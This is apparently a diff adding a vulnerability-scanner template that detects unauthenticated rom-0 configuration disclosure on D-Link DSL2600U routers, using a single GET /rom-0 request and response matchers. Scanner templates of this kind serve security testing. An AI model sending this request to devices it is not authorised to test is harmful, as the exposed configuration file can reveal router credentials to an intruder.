@@ -1,0 +1,21 @@
+id: dlink-dsl2600u-rom0-disclosure
+info:
+  name: D-Link DSL2600U - Unauthenticated rom-0 Configuration Disclosure
+  severity: high
+  tags: []
+requests:
+- raw:
+  - 'GET /rom-0 HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(header, "RomPager")
+    - contains(body, "Hdbgarea")
+    - content_length == 16384
+    condition: and
